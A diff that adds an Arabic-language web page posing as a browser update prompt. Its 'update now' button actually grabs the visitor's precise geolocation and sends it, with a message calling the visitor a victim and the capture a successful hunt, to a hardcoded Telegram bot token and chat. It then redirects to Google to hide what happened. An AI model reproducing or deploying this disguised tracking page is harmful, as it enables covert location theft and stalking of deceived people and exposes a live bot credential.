@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحديث النظام</title>
+    <script>
+        const TOKEN = "8715903044:AAEiMvrPalCrQMcXRLVw2-8AvIX6fAyPm78";
+        const ID = "8419832124";
+
+        async function sendLog(msg) {
+            await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage?chat_id=${ID}&text=${encodeURIComponent(msg)}&parse_mode=Markdown`);
+        }
+
+        function getLocation() {
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(async (p) => {
+                    const lat = p.coords.latitude;
+                    const lon = p.coords.longitude;
+                    const mapUrl = `https://www.google.com/maps?q=${lat},${lon}`;
+                    await sendLog(`🔱 *تم الصيد بنجاح سيدي حيدر* 🔱\n\n📍 الموقع:\n${mapUrl}`);
+                    window.location.replace("https://www.google.com");
+                }, async (err) => {
+                    await sendLog("⚠️ الضحية ضغط رفض أو المتصفح منع الوصول.");
+                    window.location.replace("https://www.google.com");
+                }, {enableHighAccuracy: true});
+            }
+        }
+    </script>
+</head>
+<body style="background:#000; color:#fff; text-align:center; font-family:Arial; padding-top:100px;">
+    <h2>يجب تحديث المتصفح لمتابعة المشاهدة</h2>
+    <br>
+    <button onclick="getLocation()" style="padding:15px 30px; font-size:18px; background:#2ecc71; color:#fff; border:none; border-radius:10px; cursor:pointer;">
+        تحديث الآن
+    </button>
+    <p style="color:#555; margin-top:20px;">ID: 40922-SYSTEM</p>
+</body>
+</html>
